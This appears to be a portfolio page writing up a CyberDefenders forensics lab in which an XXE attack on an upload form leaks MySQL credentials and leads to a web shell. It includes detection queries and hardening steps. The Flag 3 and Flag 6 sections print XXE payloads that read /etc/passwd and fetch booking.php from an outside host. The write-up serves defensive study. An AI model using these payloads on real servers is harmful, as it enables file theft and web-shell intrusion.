@@ -1,0 +1,289 @@
+<!DOCTYPE html>
+<html lang="en-AU">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>XXE Infiltration – XML upload to database access and a web shell</title>
+<meta name="description" content="A CyberDefenders network forensics lab: an XML External Entity attack on an upload form leaks database credentials, the attacker logs in to an internet-exposed MySQL and a web shell follows, traced in Wireshark, with Defender hunting queries and hardening steps.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<script>try{var t=localStorage.getItem("theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t)}catch(e){}</script>
+<link rel="stylesheet" href="../style.css">
+<script src="../theme.js" defer></script>
+<script src="../toc.js" defer></script>
+</head>
+<body class="write-up">
+
+<!-- build:nav -->
+<nav class="site-nav" aria-label="Main">
+  <div class="wrap">
+    <a class="nav-mark" href="../">Hanqin<span>Lyu</span></a>
+    <div class="nav-links">
+      <a href="../projects.html">Architecture</a>
+      <a href="../labs.html" aria-current="page">Write-ups</a>
+      <a href="../certifications.html">Certifications</a>
+      <a href="../index.html#about">About</a>
+      <a href="mailto:hello@hanqinlyu.com">Contact</a>
+      <span class="nav-actions">
+        <a class="btn btn-secondary btn-sm" href="../Hanqin_Lyu_Cloud_Security_Engineer_Resume.pdf">Resume ↓</a>
+        <button class="theme-toggle" type="button" aria-label="Switch colour theme">
+          <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><path d="M20 14.5A8 8 0 1 1 9.5 4a6.5 6.5 0 0 0 10.5 10.5z"/></svg>
+          <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2.5v2M12 19.5v2M4.6 4.6l1.4 1.4M18 18l1.4 1.4M2.5 12h2M19.5 12h2M4.6 19.4L6 18M18 6l1.4-1.4"/></svg>
+        </button>
+      </span>
+    </div>
+  </div>
+</nav>
+<!-- /build:nav -->
+
+<header class="hero" style="padding-bottom:48px;">
+  <div class="wrap">
+    <div class="eyebrow">Write-up / Network forensics</div>
+    <h1 class="trim trim-on-load" style="max-width:24ch;">XXE Infiltration – XML upload to database access and a web shell</h1>
+    <p class="lede">An external host scanned a public web server and found <strong>HTTP and MySQL</strong> open to the internet. It abused an XML upload form with <strong>XML External Entity (XXE)</strong> payloads, read the app's <strong>config.php</strong> and its database password, logged in to MySQL 5 minutes later and left a <strong>booking.php</strong> web shell.</p>
+    <div class="badge-row">
+      <span class="badge azure">Wireshark</span>
+      <span class="badge azure">HTTP</span>
+      <span class="badge azure">MySQL</span>
+      <span class="badge azure">T1190</span>
+      <span class="badge azure">T1552.001</span>
+      <span class="badge azure">T1078</span>
+      <span class="badge azure">T1505.003</span>
+    </div>
+    <div class="meta-row">
+      <span><time datetime="2026-12-05">5 Dec 2026</time></span>
+      <span>·</span>
+      <span>CyberDefenders</span>
+      <span>·</span>
+      <span>Easy</span>
+    </div>
+  </div>
+</header>
+
+<section class="section" id="summary" data-toc="Summary">
+  <div class="wrap">
+    <div class="section-head">
+      <h2>Summary</h2>
+      <p>3 weaknesses stacked: an XML parser that resolves external entities, a database password in a web-root file and MySQL reachable from the internet. Together they turned a file-read bug into database access in about 5 minutes.</p>
+    </div>
+    <div class="note-box">
+      <ul class="fact-list">
+        <li><strong>Source:</strong> <a href="https://cyberdefenders.org/blueteam-ctf-challenges/xxe-infiltration/">CyberDefenders – XXE Infiltration</a>.</li>
+        <li><strong>Evidence:</strong> one pcap between the attacker and the web server, analysed in Wireshark in the lab's browser VM.</li>
+        <li><strong>Root cause:</strong> XXE in <code>/review/upload.php</code>, plus MySQL 3306 exposed to the internet and the database password stored in <code>/var/www/html/config.php</code>.</li>
+        <li><strong>Impact:</strong> the <code>webuser</code> database account on <code>pageturner</code> compromised, and a web shell for persistence.</li>
+        <li><strong>ATT&amp;CK:</strong> T1595 active scanning, T1190 exploit public-facing application, T1552.001 credentials in files, T1005 data from local system, T1078 valid accounts, T1505.003 web shell, T1071.001 web protocols.</li>
+        <li><strong>Handling:</strong> the leaked database password is redacted in the text and screenshots.</li>
+      </ul>
+    </div>
+
+    <h3 class="sub-head" id="timeline">Timeline</h3>
+    <p class="table-note" style="margin-top:0;">UTC on 31 May 2024. Each flag links to the step that found it.</p>
+    <ol class="flag-timeline">
+      <li>
+        <time class="ft-time">11:47</time>
+        <span class="ft-role">Recon</span>
+        <p><strong>210.106.114.183</strong> SYN-scans the server – 10,473 TCP flows – and finds 80 and <strong>3306</strong> open. A burst of MySQL logins follows within milliseconds.</p>
+        <a class="flag-chip" href="#flag-1">Flag 1</a>
+      </li>
+      <li>
+        <time class="ft-time">11:55:09</time>
+        <span class="ft-role">XXE #1</span>
+        <p><strong>TheGreatGatsby.xml</strong> is uploaded to <code>/review/upload.php</code> with an entity pointing at <code>/etc/passwd</code>. The response is empty.</p>
+        <span class="ft-flags"><a class="flag-chip" href="#flag-2">Flag 2</a><a class="flag-chip" href="#flag-3">Flag 3</a></span>
+      </li>
+      <li class="is-attacker">
+        <time class="ft-time">12:03:12</time>
+        <span class="ft-role">XXE #3</span>
+        <p><strong>ToKillaMockingbird.xml</strong> reads <code>/var/www/html/config.php</code>; the server echoes the database credentials.</p>
+        <a class="flag-chip" href="#flag-4">Flag 4</a>
+      </li>
+      <li class="is-attacker">
+        <time class="ft-time">12:08:49</time>
+        <span class="ft-role">Database</span>
+        <p>The attacker logs in to MySQL on 3306 with the leaked credentials.</p>
+        <a class="flag-chip" href="#flag-5">Flag 5</a>
+      </li>
+      <li class="is-attacker">
+        <time class="ft-time">12:15:42</time>
+        <span class="ft-role">Web shell</span>
+        <p><strong>PrideandPrejudice.xml</strong> uses an out-of-band entity to pull <strong>booking.php</strong> from 203.0.113.15.</p>
+        <a class="flag-chip" href="#flag-6">Flag 6</a>
+      </li>
+      <li>
+        <time class="ft-time">12:16:23</time>
+        <span class="ft-role">Database</span>
+        <p>A second MySQL session.</p>
+        <a class="flag-chip" href="#flag-5">Flag 5</a>
+      </li>
+    </ol>
+
+    <h3 class="sub-head">Indicators</h3>
+    <div class="table-scroll" role="region" aria-label="Indicators of compromise" tabindex="0">
+      <table class="stack-table">
+        <thead><tr><th>Indicator</th><th>Type</th><th>Role</th></tr></thead>
+        <tbody>
+          <tr><td>210.106.114.183</td><td>IP</td><td>Attacker: scanning, XXE uploads, MySQL logins</td></tr>
+          <tr><td>203.0.113.15</td><td>IP</td><td>Attacker staging for the out-of-band entity (a TEST-NET-3 lab placeholder)</td></tr>
+          <tr><td>50.239.151.185 / pageturner4books.net</td><td>IP / host</td><td>Target web server, Apache/2.4.58 (Ubuntu)</td></tr>
+          <tr><td>POST /review/upload.php</td><td>Endpoint</td><td>XML upload vulnerable to XXE</td></tr>
+          <tr><td>TheGreatGatsby.xml, ToKillaMockingbird.xml, PrideandPrejudice.xml</td><td>File</td><td>Malicious uploads (2 more not named here)</td></tr>
+          <tr><td>/etc/passwd, /var/www/html/config.php</td><td>File read</td><td>XXE targets: the first failed, the second leaked credentials</td></tr>
+          <tr><td>webuser on pageturner</td><td>Account</td><td>Compromised MySQL account</td></tr>
+          <tr><td>booking.php</td><td>File</td><td>Web shell</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="analysis" data-toc="Analysis">
+  <div class="wrap">
+    <div class="section-head">
+      <h2>Analysis</h2>
+      <p>The attack came from outside, so I started from the earliest inbound activity and followed what the scan found. Each step has its filter, what it showed and the screenshot from my analysis.</p>
+    </div>
+    <div class="prose">
+      <article class="flag-step" id="flag-1">
+        <h3><span class="flag-chip">Flag 1</span> Reconnaissance: 2 open ports, one a database</h3>
+        <p><strong>Statistics → Conversations → TCP:</strong> one IPv4 conversation and 10,473 TCP flows – a scan. Many flows to 80 and 3306 have exactly 3 packets: SYN → SYN/ACK → RST, the half-open signature of an <strong>open</strong> port. A closed port answers in 2 packets; a filtered one in 1.</p>
+        <p>MySQL reachable from the internet is a critical misconfiguration in its own right. It is what turned a file-read bug into database access later.</p>
+        <div class="evidence">
+          <img src="images/xxe-infiltration/01-conversations-scan.jpg" alt="Wireshark TCP conversations: many 3-packet flows from 210.106.114.183 to ports 3306 and 80" loading="lazy">
+          <p class="diagram-caption">3-packet flows to 3306 and 80: both ports are open.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-2">
+        <h3><span class="flag-chip">Flag 2</span> The vulnerable endpoint</h3>
+        <pre class="code-block" tabindex="0"><code>http.request.method == "POST"</code></pre>
+        <p><code>http contains "&lt;!ENTITY"</code> matched nothing, because the payload sits inside a multipart file upload. Filtering on POST showed 5 uploads to <strong>/review/upload.php</strong>, with Referer <code>/review/form.html</code>: a review form that parses uploaded XML.</p>
+        <div class="evidence">
+          <img src="images/xxe-infiltration/02-post-upload-requests.jpg" alt="POST requests filter: 5 uploads to /review/upload.php" loading="lazy">
+          <p class="diagram-caption">5 POSTs to the upload endpoint.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-3">
+        <h3><span class="flag-chip">Flag 3</span> XXE attempt 1: /etc/passwd</h3>
+        <pre class="code-block" tabindex="0"><code>&lt;!DOCTYPE foo [
+&lt;!ELEMENT foo ANY &gt;
+&lt;!ENTITY xxe SYSTEM "file:///etc/passwd" &gt;]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;</code></pre>
+        <p>The first malicious file is <strong>TheGreatGatsby.xml</strong> – filenames copy book titles to blend into a book-review site. The server answered <code>200 OK</code> with <code>Content-Length: 0</code>: the entity was not echoed, so the attacker kept trying.</p>
+        <div class="evidence">
+          <img src="images/xxe-infiltration/03-xxe-etc-passwd.jpg" alt="Follow HTTP Stream: TheGreatGatsby.xml with an entity for file:///etc/passwd and an empty response" loading="lazy">
+          <p class="diagram-caption">Attempt 1: the entity is not returned.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-4">
+        <h3><span class="flag-chip">Flag 4</span> XXE attempt 3: the config file leaks</h3>
+        <p><strong>ToKillaMockingbird.xml</strong> pointed the entity at <code>/var/www/html/config.php</code>. At 12:03:12 the server echoed the file inside the XML response: <code>$db_host = 'localhost'</code>, <code>$db_name = 'pageturner'</code>, <code>$db_user = 'webuser'</code> and the password (redacted here).</p>
+        <p>A <code>file://</code> entity returns PHP <strong>source</strong>, not rendered output, because the XML parser reads the file directly. That is why config files are the classic XXE target.</p>
+        <div class="evidence">
+          <img src="images/xxe-infiltration/04-xxe-config-request.jpg" alt="Upload of ToKillaMockingbird.xml with an entity for file:///var/www/html/config.php" loading="lazy">
+          <p class="diagram-caption">Attempt 3 targets the app's config file.</p>
+        </div>
+        <div class="evidence">
+          <img src="images/xxe-infiltration/05-xxe-config-leak.jpg" alt="The response echoes config.php with the database host, name and user; the password is redacted" loading="lazy">
+          <p class="diagram-caption">The leaked database settings, password redacted.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-5">
+        <h3><span class="flag-chip">Flag 5</span> The credentials are used 5 minutes later</h3>
+        <pre class="code-block" tabindex="0"><code>mysql.login_request</code></pre>
+        <p>With the time display set to UTC, MySQL logins fall into 2 clusters. At 11:47:24, frames 20308–20679 are a burst within milliseconds during the scan – automated probing. Then frame <strong>88348 at 12:08:49</strong> is the first login after the leak, and frame 88422 at 12:16:23 a second session. Leak at 12:03:12, authenticated database access at 12:08:49.</p>
+        <div class="evidence">
+          <img src="images/xxe-infiltration/06-mysql-login-after-leak.jpg" alt="mysql.login_request in UTC: a burst at 11:47 and logins at 12:08:49 and 12:16:23" loading="lazy">
+          <p class="diagram-caption">Login requests before and after the leak.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+
+      <article class="flag-step" id="flag-6">
+        <h3><span class="flag-chip">Flag 6</span> Persistence: the booking.php web shell</h3>
+        <pre class="code-block" tabindex="0"><code>&lt;!ENTITY % payload SYSTEM "http://203.0.113.15/booking.php"&gt;
+&lt;!ENTITY % internals "&lt;!ENTITY file SYSTEM 'php://filter/read=convert.base64-encode/resource=%payload;'&gt;"&gt;</code></pre>
+        <p>The last upload, <strong>PrideandPrejudice.xml</strong> at 12:15:42, switched to an out-of-band parameter entity. <code>%payload</code> makes the <strong>server</strong> fetch from the attacker's host, so XXE also gives SSRF; <code>php://filter</code> Base64-encodes the result so it does not break the XML. The web shell is <strong>booking.php</strong>, named to fit a site with bookings and reviews.</p>
+        <p>The lab frames the shell as planted through the MySQL access, which fits the timeline: database logins at 12:08 and 12:16 around the 12:15 reference. The usual way is writing a file from SQL with <code>INTO OUTFILE</code>, which needs the <code>FILE</code> privilege. The trial VM's time limit ended before I pulled the exact SQL statement, so it is not shown here.</p>
+        <div class="evidence">
+          <img src="images/xxe-infiltration/07-oob-xxe-booking.jpg" alt="PrideandPrejudice.xml: parameter entities pulling http://203.0.113.15/booking.php through php://filter" loading="lazy">
+          <p class="diagram-caption">The out-of-band payload that names booking.php.</p>
+        </div>
+        <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
+      </article>
+    </div>
+  </div>
+</section>
+
+<section class="section" id="response" data-toc="Response and hardening">
+  <div class="wrap">
+    <div class="section-head">
+      <h2>Response and hardening</h2>
+      <p>Treat the web server and the database as compromised: the attacker had working credentials and a web shell.</p>
+    </div>
+    <div class="prose">
+      <h3>Respond</h3>
+      <ol>
+        <li>Block 210.106.114.183 and close 3306 to the internet at once.</li>
+        <li>Remove <code>booking.php</code> and hunt for any other new <code>.php</code> files in the web root.</li>
+        <li>Rotate the leaked database credentials.</li>
+        <li>Review the MySQL general and query logs for 12:08–12:20 UTC to see what the attacker read or wrote.</li>
+      </ol>
+
+      <h3>Detect it in Microsoft Sentinel</h3>
+      <p>Hunting starting points for Defender for Endpoint on the Linux web server (Defender for Servers), not tuned rules, and not run against this lab:</p>
+      <p><strong>Database port accepting internet connections</strong></p>
+      <pre class="code-block" tabindex="0"><code>DeviceNetworkEvents
+| where LocalPort == 3306
+| where ActionType == "InboundConnectionAccepted"
+| where RemoteIPType == "Public"
+| summarize Connections = count(), First = min(Timestamp), Last = max(Timestamp)
+          by DeviceName, RemoteIP</code></pre>
+      <p><strong>New PHP files in the web root</strong></p>
+      <pre class="code-block" tabindex="0"><code>DeviceFileEvents
+| where FolderPath startswith "/var/www/"
+| where FileName endswith ".php"
+| where ActionType in ("FileCreated", "FileModified")
+| project Timestamp, DeviceName, FolderPath, FileName,
+          InitiatingProcessFileName, InitiatingProcessAccountName</code></pre>
+      <p><strong>Web server spawning a shell</strong></p>
+      <pre class="code-block" tabindex="0"><code>DeviceProcessEvents
+| where InitiatingProcessFileName in~ ("apache2", "httpd", "php-fpm")
+| where FileName in~ ("sh", "bash", "dash", "python3", "perl")
+| project Timestamp, DeviceName, InitiatingProcessCommandLine, ProcessCommandLine</code></pre>
+      <p>If the site sits behind Azure Application Gateway WAF or Front Door, OWASP CRS rules that inspect request bodies for <code>&lt;!DOCTYPE</code> and <code>&lt;!ENTITY</code> would also block the payloads – check that body inspection covers multipart uploads.</p>
+
+      <h3>Harden</h3>
+    </div>
+    <div class="table-scroll" role="region" aria-label="Hardening controls" tabindex="0">
+      <table class="stack-table">
+        <thead><tr><th>Control</th><th>How</th><th>Breaks the chain at</th></tr></thead>
+        <tbody>
+          <tr><td>Fix the parser</td><td>Disable external entities and DTD loading; in PHP never pass <code>LIBXML_NOENT</code> or <code>LIBXML_DTDLOAD</code> for untrusted input. Validate uploads against a schema</td><td>Flags 3, 4 and 6</td></tr>
+          <tr><td>Close the database port</td><td>Bind MySQL to localhost, or allow only the app tier with an NSG or firewall</td><td>Flags 1 and 5</td></tr>
+          <tr><td>Least privilege for the app account</td><td>No <code>FILE</code> privilege for <code>webuser</code>, which blocks <code>INTO OUTFILE</code></td><td>Flag 6</td></tr>
+          <tr><td>Secrets out of the web root</td><td>Environment variables or a vault such as Azure Key Vault instead of <code>config.php</code></td><td>Flag 4</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <div class="related-box" style="margin-top:28px;">
+      <p>Lab: <a href="https://cyberdefenders.org/blueteam-ctf-challenges/xxe-infiltration/">XXE Infiltration on CyberDefenders</a>. More write-ups: <a href="../labs.html">all write-ups</a>.</p>
+    </div>
+  </div>
+</section>
+
+<footer class="site-footer">
+  <div class="wrap">
+    <p><a href="../labs.html">← Back to all write-ups</a></p>
+  </div>
+</footer>
+
+</body>
+</html>
